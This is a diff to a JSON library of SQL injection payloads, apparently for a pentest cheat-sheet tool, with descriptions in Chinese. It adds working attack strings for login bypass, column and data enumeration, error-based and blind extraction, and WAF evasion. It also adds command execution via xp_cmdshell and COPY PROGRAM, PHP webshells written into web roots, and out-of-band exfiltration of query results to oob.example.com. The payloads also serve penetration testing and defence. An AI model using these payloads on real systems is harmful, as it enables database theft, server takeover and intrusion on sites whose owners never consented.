@@ -2,7 +2,7 @@
   "kind": "payload",
   "version": 1,
   "group": "SQL 注入",
-  "categories": ["认证绕过", "联合查询", "报错注入", "盲注", "绕过技巧"],
+  "categories": ["认证绕过", "联合查询", "报错注入", "盲注", "堆叠与执行", "文件读写", "带外注入", "数据库指纹", "绕过技巧"],
   "items": [
     {
       "id": "sqli-auth-bypass",
@@ -38,12 +38,78 @@
       "source": "OWASP / PayloadsAllTheThings"
     },
     {
+      "id": "sqli-auth-or-hash",
+      "title": "恒真条件 + 井号注释",
+      "category": "认证绕过",
+      "code": "' OR 1=1#",
+      "desc": "与 classic 恒真条件等价，但用 # 收尾；部分场景会过滤 -- 后的空格，# 不受影响。",
+      "tags": ["sqli", "mysql", "login"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-auth-double-quote",
+      "title": "双引号闭合绕过",
+      "category": "认证绕过",
+      "code": "\" OR \"1\"=\"1\" -- ",
+      "desc": "参数被双引号包裹时使用，闭合方式需与后端拼接的引号类型一致。",
+      "tags": ["sqli", "login", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-auth-paren",
+      "title": "括号闭合绕过",
+      "category": "认证绕过",
+      "code": "') OR ('1'='1' -- ",
+      "desc": "拼接语句外层还有括号时，先闭合右括号再补回左括号，维持语法完整。",
+      "tags": ["sqli", "login", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-auth-user-only",
+      "title": "仅用户名位置截断密码校验",
+      "category": "认证绕过",
+      "code": "admin'-- ",
+      "desc": "用户名已知时直接在用户名位置注释掉后半段，密码随意填写；MySQL 要求 -- 后跟空格，# 可替代。",
+      "tags": ["sqli", "login", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-order-by",
+      "title": "ORDER BY 探测列数",
+      "category": "联合查询",
+      "code": "' ORDER BY 1-- -",
+      "desc": "序号从 1 递增直到页面报错，报错前的最大序号即查询列数，比逐个加 NULL 更省请求。",
+      "tags": ["sqli", "union", "columns"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
       "id": "sqli-union-null",
       "title": "联合查询探测列数",
       "category": "联合查询",
       "code": "' UNION SELECT NULL,NULL,NULL-- -",
       "desc": "逐步增减 NULL 数量直到页面正常回显，以确定查询列数。",
       "tags": ["sqli", "union"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-union-negative",
+      "title": "负数占位定位回显位",
+      "category": "联合查询",
+      "code": "-1 UNION SELECT 1,2,3-- -",
+      "desc": "原查询用负数返回空集，页面只会显示联合查询的数字，便于确认哪几列会回显。",
+      "tags": ["sqli", "union", "echo"],
       "vars": [],
       "risk": "attack",
       "source": "OWASP / PayloadsAllTheThings"
@@ -71,6 +137,28 @@
       "source": "OWASP / PayloadsAllTheThings"
     },
     {
+      "id": "sqli-union-columns",
+      "title": "联合查询枚举字段名",
+      "category": "联合查询",
+      "code": "' UNION SELECT group_concat(column_name),NULL FROM information_schema.columns WHERE table_name=0x7573657273-- -",
+      "desc": "表名用十六进制表示（示例 0x7573657273 即 users），可绕过对引号的过滤。",
+      "tags": ["sqli", "enum", "columns"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
+      "id": "sqli-union-concat",
+      "title": "单列拼接多点回显",
+      "category": "联合查询",
+      "code": "' UNION SELECT concat(user(),0x3a,database()),NULL,NULL-- -",
+      "desc": "只有一列能回显时，用 concat 把多个值拼进同一列，0x3a 为分隔符冒号。",
+      "tags": ["sqli", "union", "concat"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP / PayloadsAllTheThings"
+    },
+    {
       "id": "sqli-error-extractvalue",
       "title": "extractvalue 报错注入",
       "category": "报错注入",
@@ -93,6 +181,50 @@
       "source": "OWASP / PayloadsAllTheThings"
     },
     {
+      "id": "sqli-error-floor",
+      "title": "floor + rand 报错注入",
+      "category": "报错注入",
+      "code": "' AND (SELECT 1 FROM (SELECT COUNT(*),concat(version(),floor(rand(0)*2))x FROM information_schema.tables GROUP BY x)a)-- -",
+      "desc": "利用 GROUP BY 主键重复报错；rand(0) 固定种子保证每次结果一致，适合在 extractvalue 被禁用时使用。",
+      "tags": ["sqli", "error-based", "mysql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-error-exp",
+      "title": "exp 数值溢出报错",
+      "category": "报错注入",
+      "code": "' AND exp(~(SELECT * FROM (SELECT version())a))-- -",
+      "desc": "对子查询结果取反后传入 exp 触发溢出报错，适用于 MySQL 5.5 及以上版本。",
+      "tags": ["sqli", "error-based", "mysql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-error-mssql",
+      "title": "MSSQL 类型转换报错",
+      "category": "报错注入",
+      "code": "' AND 1=CONVERT(int,@@version)-- -",
+      "desc": "把版本字符串强转为 int 触发报错，报错信息中会带出原始内容。",
+      "tags": ["sqli", "error-based", "mssql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-error-pgsql",
+      "title": "PostgreSQL 类型转换报错",
+      "category": "报错注入",
+      "code": "' AND 1=CAST(version() AS int)-- -",
+      "desc": "把版本字符串转为整数触发 invalid input syntax 报错，从中读取版本信息。",
+      "tags": ["sqli", "error-based", "pgsql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
       "id": "sqli-boolean",
       "title": "布尔盲注判断",
       "category": "盲注",
@@ -104,12 +236,45 @@
       "source": "OWASP / PayloadsAllTheThings"
     },
     {
+      "id": "sqli-boolean-ascii",
+      "title": "ASCII 二分比较",
+      "category": "盲注",
+      "code": "' AND ASCII(SUBSTRING((SELECT database()),1,1))>100-- -",
+      "desc": "用大小比较代替等值判断，每个字符最多 7 次请求即可确定，适合脚本化跑盲注。",
+      "tags": ["sqli", "blind", "boolean"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-boolean-count",
+      "title": "子查询计数条件",
+      "category": "盲注",
+      "code": "' AND (SELECT COUNT(*) FROM information_schema.tables WHERE table_schema=database())>5-- -",
+      "desc": "把计数结果作为布尔条件，可快速确认库中表数量范围，再逐项枚举。",
+      "tags": ["sqli", "blind", "count"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
       "id": "sqli-time-mysql",
       "title": "MySQL 时间盲注",
       "category": "盲注",
       "code": "' AND IF(1=1, SLEEP(5), 0) -- ",
       "desc": "恒真时延迟 5 秒，通过响应时间判断条件是否成立。",
       "tags": ["sqli", "time-based"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-time-benchmark",
+      "title": "BENCHMARK 计算延时",
+      "category": "盲注",
+      "code": "' AND BENCHMARK(5000000,MD5(1))-- -",
+      "desc": "SLEEP 被禁用时，用高强度计算制造可观测的时间差，次数需按服务器性能调整。",
+      "tags": ["sqli", "time-based", "mysql"],
       "vars": [],
       "risk": "attack",
       "source": "公开资料"
@@ -137,9 +302,20 @@
       "source": "OWASP / PayloadsAllTheThings"
     },
     {
+      "id": "sqli-time-oracle",
+      "title": "Oracle 时间盲注",
+      "category": "盲注",
+      "code": "' AND 1=DBMS_PIPE.RECEIVE_MESSAGE('a',5)-- -",
+      "desc": "通过 DBMS_PIPE 等待指定秒数制造延迟，需当前用户具备该包的执行权限。",
+      "tags": ["sqli", "oracle", "time-based"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
       "id": "sqli-stacked",
       "title": "堆叠查询延时",
-      "category": "盲注",
+      "category": "堆叠与执行",
       "code": "'; SELECT SLEEP(5)-- ",
       "desc": "在支持堆叠查询的环境中执行第二条语句，权限受限时可能失败。",
       "tags": ["sqli", "stacked"],
@@ -148,15 +324,169 @@
       "source": "OWASP / PayloadsAllTheThings"
     },
     {
+      "id": "sqli-stacked-mssql",
+      "title": "MSSQL 堆叠延时",
+      "category": "堆叠与执行",
+      "code": "'; WAITFOR DELAY '0:0:5'-- ",
+      "desc": "SQL Server 分号堆叠写法，同样可用于无回显场景的布尔判定。",
+      "tags": ["sqli", "mssql", "stacked"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-stacked-pgsql",
+      "title": "PostgreSQL 堆叠延时",
+      "category": "堆叠与执行",
+      "code": "'; SELECT pg_sleep(5)-- ",
+      "desc": "PostgreSQL 支持多语句时可直接堆叠，配合 pg_sleep 验证。",
+      "tags": ["sqli", "pgsql", "stacked"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-xp-cmdshell",
+      "title": "xp_cmdshell 执行系统命令",
+      "category": "堆叠与执行",
+      "code": "'; EXEC master..xp_cmdshell 'whoami'-- ",
+      "desc": "需当前账号为 sysadmin 且 xp_cmdshell 已开启；仅可在获得明确授权的测试环境中验证。",
+      "tags": ["sqli", "mssql", "rce"],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-pg-copy-program",
+      "title": "PostgreSQL COPY 执行命令",
+      "category": "堆叠与执行",
+      "code": "'; COPY (SELECT '') TO PROGRAM 'id'-- ",
+      "desc": "PostgreSQL 超级用户可通过 COPY ... PROGRAM 调用系统命令，9.3 及以上版本可用。",
+      "tags": ["sqli", "pgsql", "rce"],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-load-file",
+      "title": "LOAD_FILE 读取服务器文件",
+      "category": "文件读写",
+      "code": "' UNION SELECT LOAD_FILE('/etc/passwd'),NULL-- -",
+      "desc": "需 FILE 权限且目标文件可读，返回内容会出现在回显位；Windows 下可读配置文件确认路径。",
+      "tags": ["sqli", "file-read"],
+      "vars": [],
+      "risk": "attack",
+      "source": "OWASP SQL Injection"
+    },
+    {
       "id": "sqli-outfile",
       "title": "INTO OUTFILE 写文件",
-      "category": "绕过技巧",
+      "category": "文件读写",
       "code": "' UNION SELECT '<?php system($_GET[c]); ?>' INTO OUTFILE '/var/www/html/s.php'-- -",
       "desc": "在具备 FILE 权限且 secure_file_priv 允许目标目录时，可把查询结果写入 web 目录获取执行权限；需知道可写路径，且目标文件不能已存在。",
       "tags": ["sqli", "mysql", "outfile", "rce"],
       "vars": [],
       "risk": "danger",
       "source": "OWASP SQL Injection"
+    },
+    {
+      "id": "sqli-dumpfile",
+      "title": "INTO DUMPFILE 写单行文件",
+      "category": "文件读写",
+      "code": "' UNION SELECT '<?php echo 1; ?>' INTO DUMPFILE '/var/www/html/p.php'-- -",
+      "desc": "DUMPFILE 不写行列分隔符，适合写入图片马或极简 webshell；同样要求 FILE 权限与可写目录。",
+      "tags": ["sqli", "mysql", "dumpfile", "rce"],
+      "vars": [],
+      "risk": "danger",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-oob-mysql",
+      "title": "MySQL DNS 带外",
+      "category": "带外注入",
+      "code": "' UNION SELECT LOAD_FILE(CONCAT(0x5c5c,(SELECT database()),0x2e6f6f622e6578616d706c652e636f6d5c61))-- -",
+      "desc": "0x5c5c 为反斜杠、0x2e6f6f62... 为 .oob.example.com，拼成 UNC 路径触发 DNS 解析；需 FILE 权限且数据库服务器可出网。",
+      "tags": ["sqli", "oob", "dns", "mysql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-oob-mssql",
+      "title": "MSSQL DNS / SMB 带外",
+      "category": "带外注入",
+      "code": "'; EXEC master..xp_dirtree '\\\\oob.example.com\\a'-- ",
+      "desc": "xp_dirtree 访问 UNC 路径时触发 DNS 与 SMB 请求，可在自有 DNS 日志中观察结果。",
+      "tags": ["sqli", "oob", "mssql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-oob-oracle-http",
+      "title": "Oracle UTL_HTTP 带外",
+      "category": "带外注入",
+      "code": "' UNION SELECT UTL_HTTP.REQUEST('http://oob.example.com/'||(SELECT banner FROM v$version WHERE ROWNUM=1)) FROM DUAL-- ",
+      "desc": "把查询结果拼进 URL 发起 HTTP 请求，需 UTL_HTTP 执行权限且数据库可出网。",
+      "tags": ["sqli", "oob", "oracle"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-oob-oracle-dns",
+      "title": "Oracle UTL_INADDR DNS 带外",
+      "category": "带外注入",
+      "code": "' UNION SELECT UTL_INADDR.GET_HOST_ADDRESS((SELECT banner FROM v$version WHERE ROWNUM=1)||'.oob.example.com') FROM DUAL-- ",
+      "desc": "把查询结果作为主机名前缀发起 DNS 解析，无需出网到 HTTP 端口，能看到 DNS 日志即可。",
+      "tags": ["sqli", "oob", "dns", "oracle"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-fp-mysql",
+      "title": "指纹：MySQL 主版本",
+      "category": "数据库指纹",
+      "code": "' AND @@version LIKE '5.%'-- -",
+      "desc": "布尔条件下判断主版本，5.x 与 8.x 的可用函数、默认行为差异较大。",
+      "tags": ["sqli", "fingerprint", "mysql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-fp-mssql",
+      "title": "指纹：SQL Server",
+      "category": "数据库指纹",
+      "code": "' AND @@VERSION LIKE '%Microsoft%'-- -",
+      "desc": "@@VERSION 在 SQL Server 中含 Microsoft 字样，可作为指纹判断条件。",
+      "tags": ["sqli", "fingerprint", "mssql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-fp-pgsql",
+      "title": "指纹：PostgreSQL",
+      "category": "数据库指纹",
+      "code": "' AND VERSION() LIKE 'PostgreSQL%'-- -",
+      "desc": "PostgreSQL 的 version() 返回以 PostgreSQL 开头的字符串，可直接用于布尔判断。",
+      "tags": ["sqli", "fingerprint", "pgsql"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
+    },
+    {
+      "id": "sqli-fp-oracle",
+      "title": "指纹：Oracle",
+      "category": "数据库指纹",
+      "code": "' AND (SELECT banner FROM v$version WHERE ROWNUM=1) LIKE '%Oracle%'-- -",
+      "desc": "从 v$version 读取首行 banner 判断，ROWNUM=1 保证子查询只返回一行。",
+      "tags": ["sqli", "fingerprint", "oracle"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开资料"
     },
     {
       "id": "sqli-inline-comment",
@@ -170,12 +500,45 @@
       "source": "公开 WAF 绕过资料"
     },
     {
+      "id": "sqli-comment-space",
+      "title": "注释替代空格",
+      "category": "绕过技巧",
+      "code": "'/**/UNION/**/SELECT/**/NULL-- -",
+      "desc": "用 /**/ 代替关键字间空格，针对按空格分词的关键字匹配规则。",
+      "tags": ["sqli", "waf", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开 WAF 绕过资料"
+    },
+    {
+      "id": "sqli-tab-newline",
+      "title": "制表符与换行替代空格",
+      "category": "绕过技巧",
+      "code": "'%0AAND%091=1-- -",
+      "desc": "%0A 为换行、%09 为制表符，数据库通常视作空白，但基于空格的规则可能漏判。",
+      "tags": ["sqli", "waf", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开 WAF 绕过资料"
+    },
+    {
       "id": "sqli-wide-byte",
       "title": "宽字节注入",
       "category": "绕过技巧",
       "code": "%df' OR 1=1-- ",
       "desc": "利用 GBK 编码把反斜杠吃掉，适用于使用 GBK 连接的 PHP 应用。",
       "tags": ["sqli", "gbk", "bypass"],
+      "vars": [],
+      "risk": "attack",
+      "source": "公开 WAF 绕过资料"
+    },
+    {
+      "id": "sqli-double-encode",
+      "title": "双重 URL 编码",
+      "category": "绕过技巧",
+      "code": "%2527%2520OR%25201%253D1",
+      "desc": "应用对参数解码两次时才会还原为 ' OR 1=1，可绕过只解码一次的安全设备。",
+      "tags": ["sqli", "encoding", "bypass"],
       "vars": [],
       "risk": "attack",
       "source": "公开 WAF 绕过资料"
